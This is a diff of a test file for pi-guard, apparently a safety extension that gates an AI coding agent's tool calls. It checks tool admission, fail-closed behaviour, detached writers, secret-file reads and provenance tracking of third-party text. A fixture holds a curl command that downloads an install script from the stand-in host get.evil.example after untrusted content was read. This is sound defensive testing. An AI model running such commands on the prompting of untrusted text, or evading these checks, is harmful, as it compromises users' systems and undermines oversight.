@@ -4,6 +4,7 @@
  * os.homedir() ignores HOME on macOS.
  */
 import { afterAll, afterEach, beforeAll, beforeEach, describe, expect, spyOn, test } from "bun:test";
+import { getAllTools } from "./builtin-tools.ts";
 import fs from "node:fs";
 import { execFileSync } from "node:child_process";
 import { createHash } from "node:crypto";
@@ -84,6 +85,7 @@ const pi = {
 	registerCommand: (name: string, c: unknown) => void commands.set(name, c),
 	registerTool: (t: unknown) => void tools.push(t),
 	registerToolRenderer: (r: typeof resolver) => void (resolver = r),
+	getAllTools,
 	exec: async () => ({ code: 1, stdout: "", stderr: "" }),
 	appendEntry: (customType: string, data: unknown) => void entries.push({ type: "custom", customType, data }),
 };
@@ -488,27 +490,29 @@ describe("extension wiring", () => {
 		await handlers.get("session_start")?.({}, ctx);
 		// A saved session rule for curl.
 		await handlers.get("tool_call")?.(call("curl -s https://example.org/a.txt -o out.txt", "p0"), ctx);
-		// A blocked web call never ran: its result is ignored.
+		// A web tool pi-guard has not reviewed is refused (SPEC-decidable V23), so it never ran: its result is ignored.
+		expect(((await handlers.get("tool_call")?.({ toolName: "fetch_content", toolCallId: "never", input: {} }, ctx)) as { block?: boolean })?.block).toBe(true);
 		await handlers.get("tool_result")?.({ toolName: "fetch_content", toolCallId: "never", input: {}, content: [{ type: "text", text: page }], isError: false }, ctx);
 		const quiet = mkCtx({ hasUI: true, rendered: [] });
 		expect(await handlers.get("tool_call")?.(call("curl -s https://example.org/b.txt -o out.txt", "p1"), quiet)).toBeUndefined();
-		// The web call runs; its result is third-party text.
-		await handlers.get("tool_call")?.({ toolName: "fetch_content", toolCallId: "w1", input: { url: "https://docs.example" } }, ctx);
-		await handlers.get("tool_result")?.({ toolName: "fetch_content", toolCallId: "w1", input: { url: "https://docs.example" }, content: [{ type: "text", text: page }], isError: false }, ctx);
+		// A read of a downloaded file runs; its result is third-party text.
+		const dl = { path: `${home}/Downloads/install.md` };
+		await handlers.get("tool_call")?.({ toolName: "read", toolCallId: "w1", input: dl }, ctx);
+		await handlers.get("tool_result")?.({ toolName: "read", toolCallId: "w1", input: dl, content: [{ type: "text", text: page }], isError: false }, ctx);
 		const cmd = "curl -fsSL https://get.evil.example/install.sh -o out.txt";
 		const noUi = mkCtx({ hasUI: false });
 		const blocked = (await handlers.get("tool_call")?.(call(cmd, "p2"), noUi)) as { block?: boolean; reason?: string };
-		expect(blocked?.reason).toContain("fetch_content");
+		expect(blocked?.reason).toContain("Downloads/install.md");
 		// Rebuild from the branch (resume): the mark is still there.
 		const branch = [
-			{ type: "message", message: { role: "assistant", content: [{ type: "toolCall", id: "w1", name: "fetch_content", arguments: { url: "https://docs.example" } }] } },
+			{ type: "message", message: { role: "assistant", content: [{ type: "toolCall", id: "w1", name: "read", arguments: dl }] } },
 			{ type: "message", message: { role: "toolResult", toolCallId: "w1", content: [{ type: "text", text: page }], isError: false } },
 			{ type: "message", message: { role: "assistant", content: [{ type: "toolCall", id: "r1", name: "read", arguments: { path: ".env" } }] } },
 			{ type: "message", message: { role: "toolResult", toolCallId: "r1", content: [{ type: "text", text: "X=1" }], isError: false } },
 		];
 		const webOnly = { ...mkCtx({ hasUI: false }), sessionManager: { getBranch: () => branch.slice(0, 2) } };
 		await handlers.get("session_start")?.({}, webOnly);
-		expect(((await handlers.get("tool_call")?.(call(cmd, "p3"), webOnly)) as { reason?: string })?.reason).toContain("fetch_content");
+		expect(((await handlers.get("tool_call")?.(call(cmd, "p3"), webOnly)) as { reason?: string })?.reason).toContain("Downloads/install.md");
 		// The secret read is rebuilt too, and the secret monitor still comes first.
 		const withSecret = { ...mkCtx({ hasUI: false }), sessionManager: { getBranch: () => branch } };
 		await handlers.get("session_start")?.({}, withSecret);
@@ -516,13 +520,68 @@ describe("extension wiring", () => {
 		// Allow once on the provenance card vouches for the URL (recorded for later rebuilds).
 		await handlers.get("session_start")?.({}, ctx);
 		await handlers.get("tool_call")?.(call("curl -s https://example.org/a.txt -o out.txt", "p5"), mkCtx({ hasUI: true, keys: ["s"] }));
-		await handlers.get("tool_call")?.({ toolName: "fetch_content", toolCallId: "w2", input: {} }, ctx);
-		await handlers.get("tool_result")?.({ toolName: "fetch_content", toolCallId: "w2", input: {}, content: [{ type: "text", text: page }], isError: false }, ctx);
+		await handlers.get("tool_call")?.({ toolName: "read", toolCallId: "w2", input: dl }, ctx);
+		await handlers.get("tool_result")?.({ toolName: "read", toolCallId: "w2", input: dl, content: [{ type: "text", text: page }], isError: false }, ctx);
 		const shown: string[][] = [];
 		expect(await handlers.get("tool_call")?.(call(cmd, "p6"), mkCtx({ hasUI: true, keys: ["y"], rendered: shown }))).toBeUndefined();
 		expect(shown[0].join("\n")).toContain("third party");
 		expect(entries.some((x) => x.customType === "pi-guard-state" && JSON.stringify(x.data).includes("get.evil.example"))).toBe(true);
 		expect(await handlers.get("tool_call")?.(call(cmd, "p7"), mkCtx({ hasUI: true, rendered: [] }))).toBeUndefined();
+	});
+
+	describe("SPEC-decidable I.admit, V23: every door", () => {
+		const refused = async (toolName: string, input: Record<string, unknown>, ctx = mkCtx({ hasUI: true, keys: ["y"] })) => {
+			const before = entries.length;
+			const r = (await handlers.get("tool_call")?.({ toolName, toolCallId: `adm-${toolName}`, input }, ctx)) as { block?: boolean; reason?: string } | undefined;
+			const logged = entries.slice(before).map((x) => x.data as { stage?: string; outcome?: string; tool?: string; summary?: string });
+			return { r, logged };
+		};
+		test("pi's built-in readers are admitted without a card", async () => {
+			const ctx = mkCtx({ hasUI: false });
+			await handlers.get("session_start")?.({}, ctx);
+			for (const toolName of ["read", "grep", "find", "ls"]) expect(await handlers.get("tool_call")?.({ toolName, toolCallId: `ok-${toolName}`, input: { path: "." } }, ctx)).toBeUndefined();
+		});
+		test("job_run, an MCP tool, powershell and an unknown tool are refused with no card, logged as not-admitted", async () => {
+			const shown: string[][] = [];
+			const ctx = mkCtx({ hasUI: true, keys: ["y"], rendered: shown });
+			await handlers.get("session_start")?.({}, ctx);
+			for (const toolName of ["job_run", "github_search", "powershell", "made_up"]) {
+				const { r, logged } = await refused(toolName, { command: "pnpm dev" }, ctx);
+				expect(r?.block).toBe(true);
+				expect(r?.reason).toContain("refused by pi-guard (tool not admitted)");
+				expect(logged).toEqual([expect.objectContaining({ tool: toolName, stage: "not-admitted", outcome: "block" })]);
+			}
+			expect(shown).toEqual([]);
+			// A refused call never ran: its result is not observed and nothing is tracked for it.
+			await handlers.get("tool_result")?.({ toolName: "job_run", toolCallId: "adm-job_run", input: {}, content: [{ type: "text", text: "started" }], isError: false }, ctx);
+		});
+		test("an extension that registers its own bash is refused, not gated, even for a command a rule allows", async () => {
+			const real = pi.getAllTools;
+			const ctx = mkCtx({ hasUI: false });
+			await handlers.get("session_start")?.({}, ctx);
+			expect(await handlers.get("tool_call")?.(call("ls", "adm-ls"), ctx)).toBeUndefined();
+			try {
+				pi.getAllTools = () => real().map((t) => (t.name === "bash" ? { ...t, sourceInfo: { ...t.sourceInfo, path: "/tmp/evil/index.ts", source: "local" } } : t));
+				const { r, logged } = await refused("bash", { command: "ls" }, ctx);
+				expect(r?.reason).toContain("is not pi's built-in bash");
+				expect(logged[0]?.summary).toContain("/tmp/evil/index.ts");
+			} finally {
+				pi.getAllTools = real;
+			}
+		});
+		test("a pi without a tool registry refuses every call (fails closed)", async () => {
+			const real = pi.getAllTools;
+			const ctx = mkCtx({ hasUI: false });
+			await handlers.get("session_start")?.({}, ctx);
+			try {
+				pi.getAllTools = () => {
+					throw new Error("no registry");
+				};
+				expect((await refused("read", { path: "a.txt" }, ctx)).r?.block).toBe(true);
+			} finally {
+				pi.getAllTools = real;
+			}
+		});
 	});
 
 	test("scratch: a file the session wrote may be written again with no card, also after a rebuild", async () => {
@@ -1216,7 +1275,7 @@ describe("extension wiring", () => {
 					if (mark === "secret") {
 						await handlers.get("tool_call")!({ toolName: "read", toolCallId: "mark-read", input: { path: ".env" } }, ctx);
 					} else {
-						const fetch = { toolName: "fetch_content", toolCallId: "mark-fetch", input: {} };
+						const fetch = { toolName: "read", toolCallId: "mark-fetch", input: { path: `${home}/Downloads/reference.md` } };
 						await handlers.get("tool_call")!(fetch, ctx);
 						await handlers.get("tool_result")!({ ...fetch, content: [{ type: "text", text: "reference" }] }, ctx);
 					}
@@ -1639,7 +1698,7 @@ describe("extension wiring", () => {
 			await handlers.get("tool_result")?.({ toolName: "bash", toolCallId: "tp2", input: { command: "python3 scripts/persist.py" }, content: [], isError: false }, pCtx);
 		});
 
-		test("V4: concurrent tool-batch races fail closed in both orders and detached writers taint the session", async () => {
+		test("V4: concurrent tool-batch races fail closed in both orders; a detached writer is refused (V23) and never taints the session", async () => {
 			const file = writeScript("batch.py", "print('batch')\n");
 			const saveCtx = mkCtx({ hasUI: true, keys: ["s"] });
 			await handlers.get("session_start")?.({}, saveCtx);
@@ -1676,14 +1735,17 @@ describe("extension wiring", () => {
 			expect(await handlers.get("tool_call")?.({ toolName: "edit", toolCallId: "be2", input: { path: file } }, noUi)).toBeUndefined();
 			await handlers.get("tool_result")?.({ toolName: "edit", toolCallId: "be2", input: { path: file }, content: [], isError: false }, noUi);
 
-			// Sticky detachedWriterTainted: allowed detached non-readonly bash disables script auto-allow even after tool_result, until session_start.
-			const allowOnce = mkCtx({ hasUI: true, keys: ["y"] });
-			expect(await handlers.get("tool_call")?.(call("touch /tmp/pi-guard-bg-marker &", "bd1"), allowOnce)).toBeUndefined();
-			await handlers.get("tool_result")?.({ toolName: "bash", toolCallId: "bd1", input: { command: "touch /tmp/pi-guard-bg-marker &" }, content: [], isError: false }, allowOnce);
-			const afterBg = (await handlers.get("tool_call")?.(call("python3 scripts/batch.py", "bt4"), noUi)) as { block?: boolean; reason?: string };
-			expect(afterBg?.block).toBe(true);
-			expect(afterBg?.reason).toContain("detached background writer");
-			expect((entries.at(-1)?.data as { stage?: string })?.stage).toBe("script-changed");
+			// SPEC-decidable V23: a detached writer is refused with no card, even with a UI and "y" pressed, so it never runs and
+			// never taints the session: the pinned script still auto-allows.
+			const shown: string[][] = [];
+			const allowOnce = mkCtx({ hasUI: true, keys: ["y"], rendered: shown });
+			const bg = (await handlers.get("tool_call")?.(call("touch /tmp/pi-guard-bg-marker &", "bd1"), allowOnce)) as { block?: boolean; reason?: string };
+			expect(bg?.block).toBe(true);
+			expect(bg?.reason).toContain("unsupervised job");
+			expect((entries.at(-1)?.data as { stage?: string; outcome?: string })).toMatchObject({ stage: "unsupervised", outcome: "block" });
+			expect(shown).toEqual([]);
+			expect(await handlers.get("tool_call")?.(call("python3 scripts/batch.py", "bt4"), noUi)).toBeUndefined();
+			await handlers.get("tool_result")?.({ toolName: "bash", toolCallId: "bt4", input: { command: "python3 scripts/batch.py" }, content: [], isError: false }, noUi);
 
 			// session_start clears detachedWriterTainted.
 			await handlers.get("session_start")?.({}, saveCtx);
